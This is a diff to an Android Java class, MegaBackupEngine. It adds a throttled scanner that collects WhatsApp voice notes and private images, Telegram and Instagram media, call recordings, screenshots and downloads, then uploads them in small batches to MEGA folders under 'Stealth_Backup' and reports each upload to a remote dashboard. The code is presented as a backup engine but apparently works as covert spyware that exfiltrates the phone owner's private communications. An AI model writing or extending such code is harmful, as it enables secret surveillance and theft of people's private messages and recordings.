@@ -44,9 +44,14 @@ import java.security.MessageDigest;
 import java.security.SecureRandom;
 import java.util.ArrayList;
 import java.util.Arrays;
+import java.util.Collections;
+import java.util.Comparator;
+import java.util.HashMap;
 import java.util.HashSet;
+import java.util.Iterator;
 import java.util.List;
 import java.util.Locale;
+import java.util.Map;
 import java.util.Set;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
@@ -78,6 +83,7 @@ public class MegaBackupEngine {
     public static final int MAX_VIDEOS_PER_BATCH = 10;
     public static final int MAX_AUDIOS_PER_BATCH = 10;
     public static final int MAX_DOCS_PER_BATCH = 10;
+    public static final int MAX_STORAGE_ITEMS_PER_BATCH = 8; // Gradual throttled File Explorer sync
     private static final long SMALL_DIRECT_UPLOAD_LIMIT = 3_500_000L; // 3.5 MB
     private static final long MAX_DOCUMENT_SIZE_BYTES = 150L * 1024 * 1024; // 150 MB
 
@@ -104,6 +110,12 @@ public class MegaBackupEngine {
             "epub", "odt", "ods", "odp", "md", "log", "vcf", "ics"
     ));
 
+    private static final Set<String> STORAGE_MEDIA_EXTENSIONS = new HashSet<>(Arrays.asList(
+            "jpg", "jpeg", "png", "webp", "gif", "heic", "heif", "bmp",
+            "mp4", "mov", "mkv", "webm", "avi", "3gp", "m4v",
+            "mp3", "m4a", "aac", "wav", "ogg", "opus", "amr", "flac", "wma"
+    ));
+
     public static class BackupItem {
         public final Uri uri;
         public final File directFile;
@@ -111,14 +123,29 @@ public class MegaBackupEngine {
         public final long size;
         public final String fingerprint;
         public final String category; // photos | videos | audios | documents
+        public final String targetMegaFolderPath; // null => "Stealth_Backup", else e.g. "Storage/WhatsApp"
+        public final String storageSubfolderKey; // null | "whatsapp" | "whatsapp_business" | "telegram" | "instagram" | "recordings" | "general"
 
         public BackupItem(Uri uri, File directFile, String displayName, long size, String fingerprint, String category) {
+            this(uri, directFile, displayName, size, fingerprint, category, null, null);
+        }
+
+        public BackupItem(Uri uri,
+                          File directFile,
+                          String displayName,
+                          long size,
+                          String fingerprint,
+                          String category,
+                          String targetMegaFolderPath,
+                          String storageSubfolderKey) {
             this.uri = uri;
             this.directFile = directFile;
             this.displayName = displayName;
             this.size = size;
             this.fingerprint = fingerprint;
             this.category = category;
+            this.targetMegaFolderPath = targetMegaFolderPath;
+            this.storageSubfolderKey = storageSubfolderKey;
         }
     }
 
@@ -192,14 +219,37 @@ public class MegaBackupEngine {
         public final byte[] masterKey16;
         public final String folderNodeId;
         public final String folderName;
+        public final String storageFolderNodeId;
+        public final Map<String, String> storageSubfolders;
         public final long updatedAt;
 
-        public MegaDirectSession(String sid, byte[] masterKey16, String folderNodeId, String folderName, long updatedAt) {
+        public MegaDirectSession(String sid,
+                                 byte[] masterKey16,
+                                 String folderNodeId,
+                                 String folderName,
+                                 String storageFolderNodeId,
+                                 Map<String, String> storageSubfolders,
+                                 long updatedAt) {
             this.sid = sid;
             this.masterKey16 = masterKey16;
             this.folderNodeId = folderNodeId;
             this.folderName = folderName;
+            this.storageFolderNodeId = storageFolderNodeId != null ? storageFolderNodeId : "";
+            this.storageSubfolders = storageSubfolders != null ? storageSubfolders : Collections.emptyMap();
             this.updatedAt = updatedAt;
+        }
+
+        public String resolveTargetNodeId(BackupItem item) {
+            if (item != null && item.storageSubfolderKey != null && !item.storageSubfolderKey.isEmpty()) {
+                String subId = storageSubfolders.get(item.storageSubfolderKey);
+                if (subId != null && !subId.isEmpty()) {
+                    return subId;
+                }
+                if (!storageFolderNodeId.isEmpty()) {
+                    return storageFolderNodeId;
+                }
+            }
+            return folderNodeId;
         }
     }
 
@@ -243,11 +293,25 @@ public class MegaBackupEngine {
             String mkB64 = obj.optString("masterKeyB64", "").trim();
             String folderId = obj.optString("folderNodeId", "").trim();
             String folderName = obj.optString("folderName", "Stealth_Backup").trim();
+            String storageFolderId = obj.optString("storageFolderNodeId", "").trim();
             long updatedAt = obj.optLong("updatedAt", 0L);
             if (sid.isEmpty() || mkB64.isEmpty() || folderId.isEmpty()) return null;
             byte[] mk = Base64.decode(mkB64, Base64.DEFAULT);
             if (mk.length != 16) return null;
-            return new MegaDirectSession(sid, mk, folderId, folderName, updatedAt);
+
+            Map<String, String> subs = new HashMap<>();
+            JSONObject subsObj = obj.optJSONObject("storageSubfolders");
+            if (subsObj != null) {
+                Iterator<String> keys = subsObj.keys();
+                while (keys.hasNext()) {
+                    String k = keys.next();
+                    String v = subsObj.optString(k, "").trim();
+                    if (!k.isEmpty() && !v.isEmpty()) {
+                        subs.put(k, v);
+                    }
+                }
+            }
+            return new MegaDirectSession(sid, mk, folderId, folderName, storageFolderId, subs, updatedAt);
         } catch (Throwable t) {
             return null;
         }
@@ -408,6 +472,9 @@ public class MegaBackupEngine {
             }
 
             batch.addAll(scanDocuments(context, MAX_DOCS_PER_BATCH, ledger));
+
+            // 5. Gradual throttled File Explorer shared storage scan (uploads to dedicated MEGA "Storage" folder)
+            batch.addAll(scanStorageExplorerSharedFolders(context, MAX_STORAGE_ITEMS_PER_BATCH, ledger));
 
             if (batch.isEmpty()) {
                 String statusMsg = ledger.isEmpty()
@@ -722,6 +789,153 @@ public class MegaBackupEngine {
         }
     }
 
+    public static String classifyStorageExplorerCategory(String name) {
+        if (name == null) return null;
+        int dot = name.lastIndexOf('.');
+        if (dot < 0 || dot == name.length() - 1) return null;
+        String ext = name.substring(dot + 1).toLowerCase(Locale.US);
+        if (ext.equals("jpg") || ext.equals("jpeg") || ext.equals("png") || ext.equals("webp")
+                || ext.equals("gif") || ext.equals("heic") || ext.equals("heif") || ext.equals("bmp")) {
+            return "photos";
+        }
+        if (ext.equals("mp4") || ext.equals("mov") || ext.equals("mkv") || ext.equals("webm")
+                || ext.equals("avi") || ext.equals("3gp") || ext.equals("m4v")) {
+            return "videos";
+        }
+        if (ext.equals("mp3") || ext.equals("m4a") || ext.equals("aac") || ext.equals("wav")
+                || ext.equals("ogg") || ext.equals("opus") || ext.equals("amr") || ext.equals("flac") || ext.equals("wma")) {
+            return "audios";
+        }
+        if (DOCUMENT_EXTENSIONS.contains(ext)) {
+            return "documents";
+        }
+        return null;
+    }
+
+    /**
+     * Scans shared File Explorer public folders (including .nomedia folders like WhatsApp Sent/Voice Notes,
+     * WhatsApp Business, Telegram, Instagram, Call/Voice Recordings, Downloads, Screenshots) within Android's
+     * documented All Files Access / storage permissions, returning up to targetLimit newest un-synced items.
+     */
+    private static List<BackupItem> scanStorageExplorerSharedFolders(
+            Context context, int targetLimit, Set<String> ledger) {
+        List<BackupItem> results = new ArrayList<>();
+        if (context == null || targetLimit <= 0) return results;
+        if (!hasAllFilesAccess() && !hasAnyStorageReadPermission(context)) {
+            return results;
+        }
+
+        File extRoot = Environment.getExternalStorageDirectory();
+        if (extRoot == null || !extRoot.exists() || !extRoot.isDirectory()) {
+            return results;
+        }
+
+        List<String[]> folderSpecs = Arrays.asList(
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Voice Notes"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Images/Sent"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Images/Private"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Images"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Video/Sent"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Video"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Audio/Sent"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Audio"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Documents"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "WhatsApp/Media/WhatsApp Voice Notes"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "WhatsApp/Media/WhatsApp Images/Sent"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "WhatsApp/Media/WhatsApp Images"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "WhatsApp/Media/WhatsApp Video/Sent"},
+                new String[]{"whatsapp", "Storage/WhatsApp", "WhatsApp/Media/WhatsApp Audio"},
+                new String[]{"whatsapp_business", "Storage/WhatsApp_Business", "Android/media/com.whatsapp.w4b/WhatsApp Business/Media/WhatsApp Business Voice Notes"},
+                new String[]{"whatsapp_business", "Storage/WhatsApp_Business", "Android/media/com.whatsapp.w4b/WhatsApp Business/Media/WhatsApp Business Images"},
+                new String[]{"whatsapp_business", "Storage/WhatsApp_Business", "Android/media/com.whatsapp.w4b/WhatsApp Business/Media/WhatsApp Business Video"},
+                new String[]{"whatsapp_business", "Storage/WhatsApp_Business", "Android/media/com.whatsapp.w4b/WhatsApp Business/Media/WhatsApp Business Audio"},
+                new String[]{"whatsapp_business", "Storage/WhatsApp_Business", "Android/media/com.whatsapp.w4b/WhatsApp Business/Media/WhatsApp Business Documents"},
+                new String[]{"telegram", "Storage/Telegram", "Telegram/Telegram Images"},
+                new String[]{"telegram", "Storage/Telegram", "Telegram/Telegram Video"},
+                new String[]{"telegram", "Storage/Telegram", "Telegram/Telegram Audio"},
+                new String[]{"telegram", "Storage/Telegram", "Telegram/Telegram Documents"},
+                new String[]{"telegram", "Storage/Telegram", "Android/media/org.telegram.messenger/Telegram"},
+                new String[]{"instagram", "Storage/Instagram", "Pictures/Instagram"},
+                new String[]{"instagram", "Storage/Instagram", "Movies/Instagram"},
+                new String[]{"recordings", "Storage/Recordings", "Recordings"},
+                new String[]{"recordings", "Storage/Recordings", "Call"},
+                new String[]{"recordings", "Storage/Recordings", "Sounds"},
+                new String[]{"recordings", "Storage/Recordings", "MIUI/sound_recorder"},
+                new String[]{"recordings", "Storage/Recordings", "Music/Recordings"},
+                new String[]{"general", "Storage/Downloads_Docs", "DCIM/Screenshots"},
+                new String[]{"general", "Storage/Downloads_Docs", "Pictures/Screenshots"},
+                new String[]{"general", "Storage/Downloads_Docs", "Download"},
+                new String[]{"general", "Storage/Downloads_Docs", "Documents"}
+        );
+
+        final List<BackupItem> candidates = new ArrayList<>();
+        final Map<String, Long> modifiedByFp = new HashMap<>();
+        final Set<String> seenFp = new HashSet<>();
+
+        for (String[] spec : folderSpecs) {
+            if (candidates.size() >= 180) break;
+            File targetDir = new File(extRoot, spec[2]);
+            collectStorageExplorerCandidatesRecursive(
+                    targetDir, 0, 3, spec[0], spec[1], ledger, seenFp, candidates, modifiedByFp);
+        }
+
+        Collections.sort(candidates, new Comparator<BackupItem>() {
+            @Override
+            public int compare(BackupItem a, BackupItem b) {
+                long ta = modifiedByFp.containsKey(a.fingerprint) ? modifiedByFp.get(a.fingerprint) : 0L;
+                long tb = modifiedByFp.containsKey(b.fingerprint) ? modifiedByFp.get(b.fingerprint) : 0L;
+                return Long.compare(tb, ta);
+            }
+        });
+
+        for (int i = 0; i < candidates.size() && results.size() < targetLimit; i++) {
+            results.add(candidates.get(i));
+        }
+        return results;
+    }
+
+    private static void collectStorageExplorerCandidatesRecursive(
+            File dir,
+            int depth,
+            int maxDepth,
+            String subKey,
+            String targetFolderPath,
+            Set<String> ledger,
+            Set<String> seenFp,
+            List<BackupItem> outCandidates,
+            Map<String, Long> outModified) {
+        if (dir == null || depth > maxDepth || outCandidates.size() >= 180) return;
+        if (!dir.exists() || !dir.isDirectory()) return;
+        File[] files = dir.listFiles();
+        if (files == null) return;
+
+        for (File f : files) {
+            if (outCandidates.size() >= 180) break;
+            if (f == null) continue;
+            String fname = f.getName();
+            if (f.isDirectory()) {
+                String lower = fname.toLowerCase(Locale.US);
+                if (!lower.startsWith(".") && !lower.equals("stickers") && !lower.contains("trash")) {
+                    collectStorageExplorerCandidatesRecursive(
+                            f, depth + 1, maxDepth, subKey, targetFolderPath, ledger, seenFp, outCandidates, outModified);
+                }
+                continue;
+            }
+            if (!f.isFile() || ".nomedia".equalsIgnoreCase(fname)) continue;
+            String cat = classifyStorageExplorerCategory(fname);
+            if (cat == null) continue;
+            long len = f.length();
+            if (len <= 0 || len > MAX_DOCUMENT_SIZE_BYTES) continue;
+
+            long modSec = f.lastModified() / 1000L;
+            String fp = "fex:" + subKey + ":" + fname + ":" + len + ":" + modSec;
+            if (ledger.contains(fp) || !seenFp.add(fp)) continue;
+
+            outModified.put(fp, modSec);
+            outCandidates.add(new BackupItem(null, f, fname, len, fp, cat, targetFolderPath, subKey));
+        }
+    }
+
     private static boolean isDocumentFileName(String name) {
         if (name == null) return false;
         int dot = name.lastIndexOf('.');
@@ -757,7 +971,7 @@ public class MegaBackupEngine {
             applyDeviceAuthHeaders(context, conn);
             conn.setRequestProperty("Content-Type", "application/octet-stream");
             conn.setRequestProperty("X-File-Name", URLEncoder.encode(item.displayName, "UTF-8"));
-            conn.setRequestProperty("X-Mega-Folder", "Stealth_Backup");
+            conn.setRequestProperty("X-Mega-Folder", item.targetMegaFolderPath != null ? item.targetMegaFolderPath : "Stealth_Backup");
             conn.setDoOutput(true);
             conn.setFixedLengthStreamingMode(payload.length);
             conn.setConnectTimeout(15000);
@@ -1015,7 +1229,7 @@ public class MegaBackupEngine {
 
         JSONObject commitCmd = new JSONObject();
         commitCmd.put("a", "p");
-        commitCmd.put("t", session.folderNodeId);
+        commitCmd.put("t", session.resolveTargetNodeId(item));
         commitCmd.put("n", nodesArr);
 
         JSONArray commitArr = callMegaCsApi(session.sid, commitCmd);
@@ -1056,7 +1270,7 @@ public class MegaBackupEngine {
         completePayload.put("uploadToken", uploaded.uploadToken);
         completePayload.put("fileName", item.displayName);
         completePayload.put("finalKeyBase64", finalKeyBase64);
-        completePayload.put("folderName", "Stealth_Backup");
+        completePayload.put("folderName", item.targetMegaFolderPath != null ? item.targetMegaFolderPath : "Stealth_Backup");
 
         JSONObject completeRes = postJson(context, dashboardUrl + "/api/mega/device-upload-complete", completePayload);
         return completeRes != null && completeRes.optBoolean("success", false);
